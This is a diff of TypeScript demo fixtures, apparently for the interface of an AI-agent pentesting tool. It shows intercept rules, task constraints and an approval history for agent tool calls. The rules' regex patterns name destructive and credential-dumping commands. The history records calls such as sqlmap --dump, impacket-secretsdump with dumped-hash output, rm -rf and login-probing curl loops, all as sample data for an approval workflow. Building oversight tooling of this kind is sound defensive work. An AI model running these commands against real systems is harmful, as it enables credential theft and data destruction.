+    get description() {
+      return swt("interface.m2703");
+    },
+    set description(value: string) {
+      Object.defineProperty(this, "description", { value, writable: true, enumerable: true, configurable: true });
+    },
     schema: { type: "object", properties: {} },
     agents: ["planner"],
     enabled: true,
@@ -3558,8 +4913,12 @@ export const tools: Tool[] = [
   {
     key: "nuclei_scan",
     system: false,
-    get description() { return swt("interface.m2704"); },
-    set description(value: string) { Object.defineProperty(this, "description", { value, writable: true, enumerable: true, configurable: true }); },
+    get description() {
+      return swt("interface.m2704");
+    },
+    set description(value: string) {
+      Object.defineProperty(this, "description", { value, writable: true, enumerable: true, configurable: true });
+    },
     schema: {
       type: "object",
       properties: { target: { type: "string" }, template: { type: "string" } },
@@ -3628,157 +4987,374 @@ export const llmPool: LLMPoolStatus = {
   ],
 };
 
-// ── Intercept ────────────────────────────────────────────────────────────────
-export const interceptRules: InterceptRule[] = [
+// ── Limits of the active task: goals, constraints, asset rules ───────────────
+export const taskGoals: TaskGoal[] = explorationGraph.nodes
+  .filter((node) => node.type === "goal")
+  .map((node) => ({
+    id: node.id,
+    get text() {
+      return JSON.parse(node.payload ?? "{}").text as string;
+    },
+    state: node.state,
+    origin: node.origin,
+    ts: node.ts ?? "",
+  }));
+tasks[0].goals_total = taskGoals.length;
+tasks[0].goals_met = taskGoals.filter((goal) => goal.state === "met").length;
+
+export const taskConstraints: TaskConstraint[] = [
+  {
+    id: "c1",
+    kind: "allow",
+    get text() {
+      return swt("app.demoConstraintLab");
+    },
+    set text(value: string) {
+      Object.defineProperty(this, "text", { value, writable: true, enumerable: true, configurable: true });
+    },
+    origin: "user",
+  },
+  {
+    id: "c2",
+    kind: "deny",
+    get text() {
+      return swt("app.demoConstraintProduction");
+    },
+    set text(value: string) {
+      Object.defineProperty(this, "text", { value, writable: true, enumerable: true, configurable: true });
+    },
+    origin: "user",
+  },
+];
+
+export const taskAssetRules: AssetInterceptRule[] = [
   {
     id: 1,
-    get name() { return swt("interface.m2705"); },
-    set name(value: string) { Object.defineProperty(this, "name", { value, writable: true, enumerable: true, configurable: true }); },
     enabled: true,
-    priority: 10,
+    action: "block",
+    kind: "fuzzy_domain",
+    pattern: "acme.example",
+    note: "",
+    builtin: false,
+    created_at: T("2026-07-24T09:12:00Z"),
+    updated_at: T("2026-07-24T09:12:00Z"),
+  },
+  {
+    id: 2,
+    enabled: true,
+    action: "allow",
+    kind: "fuzzy_domain",
+    pattern: "acme-lab.test",
+    note: "",
+    builtin: false,
+    created_at: T("2026-07-24T09:12:00Z"),
+    updated_at: T("2026-07-24T09:12:00Z"),
+  },
+];
+
+// ── Intercept ────────────────────────────────────────────────────────────────
+// Rules in evaluation order. #3 repeats a rule every installation starts with; #1 and
+// #2 are examples an operator adds.
+export const interceptRules: InterceptRule[] = [
+  {
+    id: 2,
+    get name() {
+      return swt("interface.m2707");
+    },
+    set name(value: string) {
+      Object.defineProperty(this, "name", { value, writable: true, enumerable: true, configurable: true });
+    },
+    enabled: true,
+    priority: 110,
     match_target: "tool_input",
     match_type: "regex",
-    pattern: "rm\\s+-rf|mkfs|dd\\s+if=",
-    action: "ask",
-    get message() { return swt("interface.m2706"); },
-    set message(value: string) { Object.defineProperty(this, "message", { value, writable: true, enumerable: true, configurable: true }); },
-    timeout_enabled: true,
-    timeout_seconds: 120,
+    pattern: "acme\\.example|192\\.0\\.2\\.",
+    action: "deny",
+    get message() {
+      return swt("interface.m2708");
+    },
+    set message(value: string) {
+      Object.defineProperty(this, "message", { value, writable: true, enumerable: true, configurable: true });
+    },
+    timeout_enabled: false,
+    timeout_seconds: 0,
     timeout_action: "deny",
     created_at: T("2026-07-20T10:00:00Z"),
     updated_at: T("2026-07-20T10:00:00Z"),
   },
   {
-    id: 2,
-    get name() { return swt("interface.m2707"); },
-    set name(value: string) { Object.defineProperty(this, "name", { value, writable: true, enumerable: true, configurable: true }); },
+    id: 3,
+    get name() {
+      return swt("interface.m2709");
+    },
+    set name(value: string) {
+      Object.defineProperty(this, "name", { value, writable: true, enumerable: true, configurable: true });
+    },
     enabled: true,
-    priority: 20,
+    priority: 100,
     match_target: "tool_input",
-    match_type: "string",
-    pattern: "exfil",
+    match_type: "regex",
+    pattern: "(?i)\\brm\\b.{0,80}(?:-[a-z]*r[a-z]*f[a-z]*|--recursive|--no-preserve-root)",
     action: "deny",
-    get message() { return swt("interface.m2708"); },
-    set message(value: string) { Object.defineProperty(this, "message", { value, writable: true, enumerable: true, configurable: true }); },
+    get message() {
+      return swt("interface.m2710");
+    },
+    set message(value: string) {
+      Object.defineProperty(this, "message", { value, writable: true, enumerable: true, configurable: true });
+    },
     timeout_enabled: false,
     timeout_seconds: 0,
     timeout_action: "deny",
-    created_at: T("2026-07-21T10:00:00Z"),
-    updated_at: T("2026-07-21T10:00:00Z"),
+    created_at: T("2026-07-20T09:00:00Z"),
+    updated_at: T("2026-07-20T09:00:00Z"),
+  },
+  {
+    id: 1,
+    get name() {
+      return swt("interface.m2705");
+    },
+    set name(value: string) {
+      Object.defineProperty(this, "name", { value, writable: true, enumerable: true, configurable: true });
+    },
+    enabled: true,
+    priority: 50,
+    match_target: "tool_input",
+    match_type: "regex",
+    pattern: "mysqldump|secretsdump|--dump",
+    action: "ask",
+    get message() {
+      return swt("interface.m2706");
+    },
+    set message(value: string) {
+      Object.defineProperty(this, "message", { value, writable: true, enumerable: true, configurable: true });
+    },
+    timeout_enabled: true,
+    timeout_seconds: 120,
+    timeout_action: "deny",
+    created_at: T("2026-07-20T10:05:00Z"),
+    updated_at: T("2026-07-20T10:05:00Z"),
   },
 ];
 
-export const interceptPending: InterceptPending[] = [
+// Newest first, one record for each way a call can be settled.
+export const interceptHistory: InterceptApprovalRow[] = [
   {
-    id: 101,
+    id: 95,
     rule_id: 1,
     task_id: "t-acme-web",
     agent_name: "work#3",
-    tool_name: "bash",
-    tool_input: { command: "mysqldump -h 203.0.113.10 -uroot acme_prod > /tmp/dump.sql" },
+    tool_name: "Bash",
+    tool_input: { command: "sqlmap -u 'https://www.acme-lab.test/search?q=1' --batch --dump -T users" },
     status: "pending",
-    get reason() { return swt("interface.m2709"); },
-    set reason(value: string) { Object.defineProperty(this, "reason", { value, writable: true, enumerable: true, configurable: true }); },
+    decision_source: "rule",
+    decided_by: "",
+    get reason() {
+      return swt("interface.m2706");
+    },
+    set reason(value: string) {
+      Object.defineProperty(this, "reason", { value, writable: true, enumerable: true, configurable: true });
+    },
     created_at: T("2026-07-26T03:58:00Z"),
-  },
-];
-
-export const interceptHistory: InterceptApprovalRow[] = [
-  {
-    id: 90,
-    rule_id: 1,
-    task_id: "t-acme-web",
-    agent_name: "work#1",
-    tool_name: "bash",
-    tool_input: { command: "dd if=/dev/zero of=/tmp/x" },
-    status: "denied",
-    get reason() { return swt("interface.m2705"); },
-    set reason(value: string) { Object.defineProperty(this, "reason", { value, writable: true, enumerable: true, configurable: true }); },
-    created_at: T("2026-07-25T20:00:00Z"),
-    decided_at: T("2026-07-25T20:01:00Z"),
     conv_title: "",
     conv_agent_key: "",
-    get rule_name() { return swt("interface.m2705"); },
-    set rule_name(value: string) { Object.defineProperty(this, "rule_name", { value, writable: true, enumerable: true, configurable: true }); },
+    get rule_name() {
+      return swt("interface.m2705");
+    },
+    set rule_name(value: string) {
+      Object.defineProperty(this, "rule_name", { value, writable: true, enumerable: true, configurable: true });
+    },
   },
   {
-    id: 91,
-    task_id: "t-acme-api",
-    agent_name: "work#2",
-    tool_name: "bash",
-    tool_input: { command: "rm -rf /var/www/html" },
-    status: "denied",
-    get reason() { return swt("interface.m2710"); },
-    set reason(value: string) { Object.defineProperty(this, "reason", { value, writable: true, enumerable: true, configurable: true }); },
-    created_at: T("2026-07-25T18:00:00Z"),
-    decided_at: T("2026-07-25T18:00:05Z"),
+    id: 94,
+    task_id: "t-acme-web",
+    agent_name: "work#1",
+    tool_name: "Write",
+    tool_input: {
+      path: "reports/summary.md",
+      get content() {
+        return swt("interface.m2712");
+      },
+      set content(value: string) {
+        Object.defineProperty(this, "content", { value, writable: true, enumerable: true, configurable: true });
+      },
+    },
+    status: "allowed",
+    decision_source: "model",
+    decided_by: "model",
+    get reason() {
+      return swt("interface.m2713");
+    },
+    set reason(value: string) {
+      Object.defineProperty(this, "reason", { value, writable: true, enumerable: true, configurable: true });
+    },
+    created_at: T("2026-07-26T03:30:00Z"),
+    decided_at: T("2026-07-26T03:30:02Z"),
     conv_title: "",
     conv_agent_key: "",
     rule_name: "",
+  },
+  {
+    id: 93,
+    rule_id: 1,
+    task_id: "t-acme-web",
+    agent_name: "work#13",
+    tool_name: "Bash",
+    tool_input: { command: "impacket-secretsdump acme.local/svc_deploy@10.10.10.10 -just-dc" },
+    status: "allowed",
+    decision_source: "rule",
+    decided_by: "human",
+    get reason() {
+      return swt("interface.m2706");
+    },
+    set reason(value: string) {
+      Object.defineProperty(this, "reason", { value, writable: true, enumerable: true, configurable: true });
+    },
+    created_at: T("2026-07-26T00:05:00Z"),
+    decided_at: T("2026-07-26T00:06:00Z"),
+    conv_title: "",
+    conv_agent_key: "",
+    get rule_name() {
+      return swt("interface.m2705");
+    },
+    set rule_name(value: string) {
+      Object.defineProperty(this, "rule_name", { value, writable: true, enumerable: true, configurable: true });
+    },
   },
   {
     id: 92,
     rule_id: 2,
     task_id: "t-acme-web",
-    agent_name: "work#13",
-    tool_name: "bash",
-    tool_input: { command: "impacket-secretsdump acme.local/svc_deploy@10.10.10.10 -just-dc" },
-    status: "allowed",
-    get reason() { return swt("interface.m2707"); },
-    set reason(value: string) { Object.defineProperty(this, "reason", { value, writable: true, enumerable: true, configurable: true }); },
-    created_at: T("2026-07-26T00:05:00Z"),
-    decided_at: T("2026-07-26T00:06:00Z"),
+    agent_name: "work#4",
+    tool_name: "Bash",
+    tool_input: { command: "curl -s https://www.acme.example/login" },
+    status: "denied",
+    decision_source: "rule",
+    decided_by: "rule",
+    get reason() {
+      return swt("interface.m2708");
+    },
+    set reason(value: string) {
+      Object.defineProperty(this, "reason", { value, writable: true, enumerable: true, configurable: true });
+    },
+    created_at: T("2026-07-25T21:10:00Z"),
+    decided_at: T("2026-07-25T21:10:00Z"),
     conv_title: "",
     conv_agent_key: "",
-    get rule_name() { return swt("interface.m2707"); },
-    set rule_name(value: string) { Object.defineProperty(this, "rule_name", { value, writable: true, enumerable: true, configurable: true }); },
+    get rule_name() {
+      return swt("interface.m2707");
+    },
+    set rule_name(value: string) {
+      Object.defineProperty(this, "rule_name", { value, writable: true, enumerable: true, configurable: true });
+    },
   },
   {
-    id: 93,
-    task_id: "t-acme-web",
-    agent_name: "work#7",
-    tool_name: "bash",
-    tool_input: { command: 'mysql -e "DROP TABLE users_bak_0921"' },
-    status: "pending",
-    get reason() { return swt("interface.m2711"); },
-    set reason(value: string) { Object.defineProperty(this, "reason", { value, writable: true, enumerable: true, configurable: true }); },
-    created_at: T("2026-07-25T15:14:00Z"),
+    id: 91,
+    rule_id: 1,
+    task_id: "t-acme-api",
+    agent_name: "work#2",
+    tool_name: "Bash",
+    tool_input: { command: "sqlmap -u 'https://api.acme-lab.test/v1/orders?id=1' --batch --dump-all" },
+    status: "denied",
+    decision_source: "rule",
+    decided_by: "human",
+    get reason() {
+      return swt("interface.m2706");
+    },
+    set reason(value: string) {
+      Object.defineProperty(this, "reason", { value, writable: true, enumerable: true, configurable: true });
+    },
+    created_at: T("2026-07-25T20:00:00Z"),
+    decided_at: T("2026-07-25T20:01:00Z"),
     conv_title: "",
     conv_agent_key: "",
-    rule_name: "",
+    get rule_name() {
+      return swt("interface.m2705");
+    },
+    set rule_name(value: string) {
+      Object.defineProperty(this, "rule_name", { value, writable: true, enumerable: true, configurable: true });
+    },
+  },
+  {
+    id: 90,
+    rule_id: 3,
+    task_id: "t-acme-api",
+    agent_name: "work#2",
+    tool_name: "Bash",
+    tool_input: { command: "rm -rf /var/www/html" },
+    status: "denied",
+    decision_source: "rule",
+    decided_by: "rule",
+    get reason() {
+      return swt("interface.m2710");
+    },
+    set reason(value: string) {
+      Object.defineProperty(this, "reason", { value, writable: true, enumerable: true, configurable: true });
+    },
+    created_at: T("2026-07-25T18:00:00Z"),
+    decided_at: T("2026-07-25T18:00:00Z"),
+    conv_title: "",
+    conv_agent_key: "",
+    get rule_name() {
+      return swt("interface.m2709");
+    },
+    set rule_name(value: string) {
+      Object.defineProperty(this, "rule_name", { value, writable: true, enumerable: true, configurable: true });
+    },
   },
 ];
 
-// Approval detail fixtures use harmless report-writing examples.
-interceptHistory.unshift({
-  id: 94,
-  task_id: "t-acme-web",
-  agent_name: "work#1",
-  tool_name: "Write",
-  tool_input: { path: "reports/summary.md", get content() { return swt("interface.m2712"); },
-    set content(value: string) { Object.defineProperty(this, "content", { value, writable: true, enumerable: true, configurable: true }); } },
-  status: "allowed",
-  decision_source: "model",
-  get reason() { return swt("interface.m2713"); },
-    set reason(value: string) { Object.defineProperty(this, "reason", { value, writable: true, enumerable: true, configurable: true }); },
-  created_at: T("2026-07-26T08:00:00Z"),
-  decided_at: T("2026-07-26T08:00:02Z"),
-  conv_title: "",
-  conv_agent_key: "",
-  rule_name: "",
-});
+export const interceptPending: InterceptPending[] = interceptHistory.filter((row) => row.status === "pending");
 
 export const interceptDetails: Record<number, InterceptAudit> = {
+  95: {
+    run_id: "demo-run-export-review",
+    tool_use_id: "call-export-review",
+    correlation: "exact",
+    input_digest: "c5d670aec5d670aec5d670aec5d670aec5d670aec5d670aec5d670aec5d695ae1234",
+    get user_message() {
+      return swt("interface.m2718");
+    },
+    set user_message(value: string) {
+      Object.defineProperty(this, "user_message", { value, writable: true, enumerable: true, configurable: true });
+    },
+    context: [],
+    captured_at: T("2026-07-26T03:58:00Z"),
+    initial_action: "ask",
+    get initial_reason() {
+      return swt("interface.m2706");
+    },
+    set initial_reason(value: string) {
+      Object.defineProperty(this, "initial_reason", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get rule_name() {
+      return swt("interface.m2705");
+    },
+    set rule_name(value: string) {
+      Object.defineProperty(this, "rule_name", { value, writable: true, enumerable: true, configurable: true });
+    },
+    execution_status: "not_started",
+  },
   94: {
     run_id: "demo-run-report",
     tool_use_id: "call-write-report",
     correlation: "exact",
     input_digest: "a3b458eca3b458eca3b458eca3b458eca3b458eca3b458eca3b458eca3b458ec1234",
-    get user_message() { return swt("interface.m2714"); },
-    set user_message(value: string) { Object.defineProperty(this, "user_message", { value, writable: true, enumerable: true, configurable: true }); },
+    get user_message() {
+      return swt("interface.m2714");
+    },
+    set user_message(value: string) {
+      Object.defineProperty(this, "user_message", { value, writable: true, enumerable: true, configurable: true });
+    },
     context: [
-      { kind: "user", get text() { return swt("interface.m2715"); },
-    set text(value: string) { Object.defineProperty(this, "text", { value, writable: true, enumerable: true, configurable: true }); } },
+      {
+        kind: "user",
+        get text() {
+          return swt("interface.m2715");
+        },
+        set text(value: string) {
+          Object.defineProperty(this, "text", { value, writable: true, enumerable: true, configurable: true });
+        },
+      },
       {
         kind: "tool_use",
         tool: "Read",
@@ -3789,36 +5365,148 @@ export const interceptDetails: Record<number, InterceptAudit> = {
         kind: "tool_result",
         tool: "Read",
         tool_use_id: "call-read-evidence",
-        get text() { return swt("interface.m2716"); },
-    set text(value: string) { Object.defineProperty(this, "text", { value, writable: true, enumerable: true, configurable: true }); },
+        get text() {
+          return swt("interface.m2716");
+        },
+        set text(value: string) {
+          Object.defineProperty(this, "text", { value, writable: true, enumerable: true, configurable: true });
+        },
       },
     ],
-    captured_at: T("2026-07-26T08:00:00Z"),
+    captured_at: T("2026-07-26T03:30:00Z"),
     initial_action: "allow",
-    get initial_reason() { return swt("interface.m2713"); },
-    set initial_reason(value: string) { Object.defineProperty(this, "initial_reason", { value, writable: true, enumerable: true, configurable: true }); },
+    get initial_reason() {
+      return swt("interface.m2713");
+    },
+    set initial_reason(value: string) {
+      Object.defineProperty(this, "initial_reason", { value, writable: true, enumerable: true, configurable: true });
+    },
     effective_action: "allow",
     config_digest: "b4c569fdb4c569fdb4c569fdb4c569fdb4c569fdb4c569fdb4c569fdb4c569fd1234",
     profile_id: 1,
     execution_status: "succeeded",
-    get output() { return swt("interface.m2717"); },
-    set output(value: string) { Object.defineProperty(this, "output", { value, writable: true, enumerable: true, configurable: true }); },
-    execution_ended_at: T("2026-07-26T08:00:03Z"),
+    get output() {
+      return swt("interface.m2717");
+    },
+    set output(value: string) {
+      Object.defineProperty(this, "output", { value, writable: true, enumerable: true, configurable: true });
+    },
+    execution_ended_at: T("2026-07-26T03:30:03Z"),
   },
   93: {
-    run_id: "demo-run-review",
-    tool_use_id: "call-pending-review",
+    run_id: "demo-run-domain-check",
+    tool_use_id: "call-domain-check",
     correlation: "exact",
-    input_digest: "c5d670aec5d670aec5d670aec5d670aec5d670aec5d670aec5d670aec5d670ae1234",
-    get user_message() { return swt("interface.m2718"); },
-    set user_message(value: string) { Object.defineProperty(this, "user_message", { value, writable: true, enumerable: true, configurable: true }); },
+    input_digest: "c5d670aec5d670aec5d670aec5d670aec5d670aec5d670aec5d670aec5d693ae1234",
+    get user_message() {
+      return swt("interface.m2718");
+    },
+    set user_message(value: string) {
+      Object.defineProperty(this, "user_message", { value, writable: true, enumerable: true, configurable: true });
+    },
     context: [],
-    captured_at: T("2026-07-25T15:14:00Z"),
+    captured_at: T("2026-07-26T00:05:00Z"),
     initial_action: "ask",
-    get initial_reason() { return swt("interface.m2719"); },
-    set initial_reason(value: string) { Object.defineProperty(this, "initial_reason", { value, writable: true, enumerable: true, configurable: true }); },
-    profile_id: 1,
-    execution_status: "not_started",
+    get initial_reason() {
+      return swt("interface.m2706");
+    },
+    set initial_reason(value: string) {
+      Object.defineProperty(this, "initial_reason", { value, writable: true, enumerable: true, configurable: true });
+    },
+    effective_action: "allow",
+    get decision_reason() {
+      return swt("interface.m2835");
+    },
+    set decision_reason(value: string) {
+      Object.defineProperty(this, "decision_reason", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get rule_name() {
+      return swt("interface.m2705");
+    },
+    set rule_name(value: string) {
+      Object.defineProperty(this, "rule_name", { value, writable: true, enumerable: true, configurable: true });
+    },
+    execution_status: "succeeded",
+    output: "[*] Dumping Domain Credentials (domain\\uid:rid:lmhash:nthash)\n[*] Cleaning up...",
+    execution_ended_at: T("2026-07-26T00:06:21Z"),
+  },
+  92: {
+    run_id: "demo-run-production-address",
+    tool_use_id: "call-production-address",
+    correlation: "exact",
+    input_digest: "c5d670aec5d670aec5d670aec5d670aec5d670aec5d670aec5d670aec5d692ae1234",
+    user_message: "",
+    context: [],
+    captured_at: T("2026-07-25T21:10:00Z"),
+    initial_action: "deny",
+    get initial_reason() {
+      return swt("interface.m2708");
+    },
+    set initial_reason(value: string) {
+      Object.defineProperty(this, "initial_reason", { value, writable: true, enumerable: true, configurable: true });
+    },
+    effective_action: "deny",
+    get rule_name() {
+      return swt("interface.m2707");
+    },
+    set rule_name(value: string) {
+      Object.defineProperty(this, "rule_name", { value, writable: true, enumerable: true, configurable: true });
+    },
+    execution_status: "not_executed",
+  },
+  91: {
+    run_id: "demo-run-api-export",
+    tool_use_id: "call-api-export",
+    correlation: "exact",
+    input_digest: "c5d670aec5d670aec5d670aec5d670aec5d670aec5d670aec5d670aec5d691ae1234",
+    user_message: "",
+    context: [],
+    captured_at: T("2026-07-25T20:00:00Z"),
+    initial_action: "ask",
+    get initial_reason() {
+      return swt("interface.m2706");
+    },
+    set initial_reason(value: string) {
+      Object.defineProperty(this, "initial_reason", { value, writable: true, enumerable: true, configurable: true });
+    },
+    effective_action: "deny",
+    get decision_reason() {
+      return swt("interface.m2836");
+    },
+    set decision_reason(value: string) {
+      Object.defineProperty(this, "decision_reason", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get rule_name() {
+      return swt("interface.m2705");
+    },
+    set rule_name(value: string) {
+      Object.defineProperty(this, "rule_name", { value, writable: true, enumerable: true, configurable: true });
+    },
+    execution_status: "not_executed",
+  },
+  90: {
+    run_id: "demo-run-forced-delete",
+    tool_use_id: "call-forced-delete",
+    correlation: "exact",
+    input_digest: "c5d670aec5d670aec5d670aec5d670aec5d670aec5d670aec5d670aec5d690ae1234",
+    user_message: "",
+    context: [],
+    captured_at: T("2026-07-25T18:00:00Z"),
+    initial_action: "deny",
+    get initial_reason() {
+      return swt("interface.m2710");
+    },
+    set initial_reason(value: string) {
+      Object.defineProperty(this, "initial_reason", { value, writable: true, enumerable: true, configurable: true });
+    },
+    effective_action: "deny",
+    get rule_name() {
+      return swt("interface.m2709");
+    },
+    set rule_name(value: string) {
+      Object.defineProperty(this, "rule_name", { value, writable: true, enumerable: true, configurable: true });
+    },
+    execution_status: "not_executed",
   },
 };
 
@@ -3827,8 +5515,12 @@ export const conversations: Conversation[] = [
   {
     id: 1,
     agent_key: "mainagent",
-    get title() { return swt("interface.m2720"); },
-    set title(value: string) { Object.defineProperty(this, "title", { value, writable: true, enumerable: true, configurable: true }); },
+    get title() {
+      return swt("interface.m2720");
+    },
+    set title(value: string) {
+      Object.defineProperty(this, "title", { value, writable: true, enumerable: true, configurable: true });
+    },
     llm_profile_id: 1,
     pinned: true,
     pinned_at: T("2026-07-26T04:00:00Z"),
@@ -3838,8 +5530,12 @@ export const conversations: Conversation[] = [
   {
     id: 2,
     agent_key: "mainagent",
-    get title() { return swt("interface.m2721"); },
-    set title(value: string) { Object.defineProperty(this, "title", { value, writable: true, enumerable: true, configurable: true }); },
+    get title() {
+      return swt("interface.m2721");
+    },
+    set title(value: string) {
+      Object.defineProperty(this, "title", { value, writable: true, enumerable: true, configurable: true });
+    },
     llm_profile_id: 2,
     created_at: T("2026-07-24T16:00:00Z"),
     updated_at: T("2026-07-24T17:20:00Z"),
@@ -3847,8 +5543,12 @@ export const conversations: Conversation[] = [
   {
     id: 3,
     agent_key: "mainagent",
-    get title() { return swt("interface.m2722"); },
-    set title(value: string) { Object.defineProperty(this, "title", { value, writable: true, enumerable: true, configurable: true }); },
+    get title() {
+      return swt("interface.m2722");
+    },
+    set title(value: string) {
+      Object.defineProperty(this, "title", { value, writable: true, enumerable: true, configurable: true });
+    },
     llm_profile_id: 1,
     created_at: T("2026-07-25T15:45:00Z"),
     updated_at: T("2026-07-26T00:25:00Z"),
@@ -3857,15 +5557,29 @@ export const conversations: Conversation[] = [
 
 export const conversationMessages: Record<number, Activity[]> = {
   1: [
-    { seq: 1, worker: "user", ts: T("2026-07-25T10:00:00Z"), kind: "user", get summary() { return swt("interface.m2723"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } },
+    {
+      seq: 1,
+      worker: "user",
+      ts: T("2026-07-25T10:00:00Z"),
+      kind: "user",
+      get summary() {
+        return swt("interface.m2723");
+      },
+      set summary(value: string) {
+        Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+      },
+    },
     {
       seq: 2,
       worker: "mainagent",
       ts: T("2026-07-25T10:00:04Z"),
       kind: "thinking",
-      get summary() { return swt("interface.m2724"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); },
+      get summary() {
+        return swt("interface.m2724");
+      },
+      set summary(value: string) {
+        Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+      },
     },
     {
       seq: 3,
@@ -3874,7 +5588,7 @@ export const conversationMessages: Record<number, Activity[]> = {
       kind: "tool_use",
       tool: "bash",
       tool_use_id: "c11",
-      summary: "curl -s https://admin.acme.com/login | grep -Eo 'element-ui|captcha|csrf'",
+      summary: "curl -s https://admin.acme-lab.test/login | grep -Eo 'element-ui|captcha|csrf'",
     },
     {
       seq: 4,
@@ -3884,8 +5598,12 @@ export const conversationMessages: Record<number, Activity[]> = {
       tool: "bash",
       tool_use_id: "c11",
       summary: "element-ui\ncsrf",
-      get detail() { return swt("interface.m2725"); },
-    set detail(value: string) { Object.defineProperty(this, "detail", { value, writable: true, enumerable: true, configurable: true }); },
+      get detail() {
+        return swt("interface.m2725");
+      },
+      set detail(value: string) {
+        Object.defineProperty(this, "detail", { value, writable: true, enumerable: true, configurable: true });
+      },
     },
     {
       seq: 5,
@@ -3895,7 +5613,7 @@ export const conversationMessages: Record<number, Activity[]> = {
       tool: "bash",
       tool_use_id: "c12",
       summary:
-        "for i in 1 2 3 4 5; do curl -s -o /dev/null -w '%{http_code}\\n' -d 'username=x&password=y' https://admin.acme.com/login; done",
+        "for i in 1 2 3 4 5; do curl -s -o /dev/null -w '%{http_code}\\n' -d 'username=x&password=y' https://admin.acme-lab.test/login; done",
     },
     {
       seq: 6,
@@ -3905,26 +5623,48 @@ export const conversationMessages: Record<number, Activity[]> = {
       tool: "bash",
       tool_use_id: "c12",
       summary: "401\\n401\\n401\\n401\\n401",
-      get detail() { return swt("interface.m2726"); },
-    set detail(value: string) { Object.defineProperty(this, "detail", { value, writable: true, enumerable: true, configurable: true }); },
+      get detail() {
+        return swt("interface.m2726");
+      },
+      set detail(value: string) {
+        Object.defineProperty(this, "detail", { value, writable: true, enumerable: true, configurable: true });
+      },
     },
     {
       seq: 7,
       worker: "mainagent",
       ts: T("2026-07-25T10:00:30Z"),
       kind: "text",
-      get summary() { return swt("interface.m2727"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); },
+      get summary() {
+        return swt("interface.m2727");
+      },
+      set summary(value: string) {
+        Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+      },
     },
-    { seq: 8, worker: "user", ts: T("2026-07-26T03:40:00Z"), kind: "user", get summary() { return swt("interface.m2728"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } },
+    {
+      seq: 8,
+      worker: "user",
+      ts: T("2026-07-26T03:40:00Z"),
+      kind: "user",
+      get summary() {
+        return swt("interface.m2728");
+      },
+      set summary(value: string) {
+        Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+      },
+    },
     {
       seq: 9,
       worker: "mainagent",
       ts: T("2026-07-26T03:40:05Z"),
       kind: "text",
-      get summary() { return swt("interface.m2729"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); },
+      get summary() {
+        return swt("interface.m2729");
+      },
+      set summary(value: string) {
+        Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+      },
     },
   ],
   2: [
@@ -3933,16 +5673,24 @@ export const conversationMessages: Record<number, Activity[]> = {
       worker: "user",
       ts: T("2026-07-24T16:00:00Z"),
       kind: "user",
-      get summary() { return swt("interface.m2730"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); },
+      get summary() {
+        return swt("interface.m2730");
+      },
+      set summary(value: string) {
+        Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+      },
     },
     {
       seq: 2,
       worker: "mainagent",
       ts: T("2026-07-24T16:00:05Z"),
       kind: "thinking",
-      get summary() { return swt("interface.m2731"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); },
+      get summary() {
+        return swt("interface.m2731");
+      },
+      set summary(value: string) {
+        Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+      },
     },
     {
       seq: 3,
@@ -3951,7 +5699,7 @@ export const conversationMessages: Record<number, Activity[]> = {
       kind: "tool_use",
       tool: "bash",
       tool_use_id: "c21",
-      summary: "curl -s https://api.acme.com/v1/users/me -H 'Authorization: Bearer <self>' | jq '{id,role}'",
+      summary: "curl -s https://api.acme-lab.test/v1/users/me -H 'Authorization: Bearer <self>' | jq '{id,role}'",
     },
     {
       seq: 4,
@@ -3961,8 +5709,12 @@ export const conversationMessages: Record<number, Activity[]> = {
       tool: "bash",
       tool_use_id: "c21",
       summary: '{ "id": 42, "role": "user" }',
-      get detail() { return swt("interface.m2732"); },
-    set detail(value: string) { Object.defineProperty(this, "detail", { value, writable: true, enumerable: true, configurable: true }); },
+      get detail() {
+        return swt("interface.m2732");
+      },
+      set detail(value: string) {
+        Object.defineProperty(this, "detail", { value, writable: true, enumerable: true, configurable: true });
+      },
     },
     {
       seq: 5,
@@ -3971,8 +5723,12 @@ export const conversationMessages: Record<number, Activity[]> = {
       kind: "tool_use",
       tool: "bash",
       tool_use_id: "c22",
-      get summary() { return swt("interface.m2733"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); },
+      get summary() {
+        return swt("interface.m2733");
+      },
+      set summary(value: string) {
+        Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+      },
     },
     {
       seq: 6,
@@ -3982,16 +5738,24 @@ export const conversationMessages: Record<number, Activity[]> = {
       tool: "bash",
       tool_use_id: "c22",
       summary: '{"alg":"HS256","typ":"JWT"}',
-      get detail() { return swt("interface.m2734"); },
-    set detail(value: string) { Object.defineProperty(this, "detail", { value, writable: true, enumerable: true, configurable: true }); },
+      get detail() {
+        return swt("interface.m2734");
+      },
+      set detail(value: string) {
+        Object.defineProperty(this, "detail", { value, writable: true, enumerable: true, configurable: true });
+      },
     },
     {
       seq: 7,
       worker: "mainagent",
       ts: T("2026-07-24T16:01:00Z"),
       kind: "text",
-      get summary() { return swt("interface.m2735"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); },
+      get summary() {
+        return swt("interface.m2735");
+      },
+      set summary(value: string) {
+        Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+      },
     },
   ],
   3: [
@@ -4000,32 +5764,48 @@ export const conversationMessages: Record<number, Activity[]> = {
       worker: "user",
       ts: T("2026-07-25T15:45:00Z"),
       kind: "user",
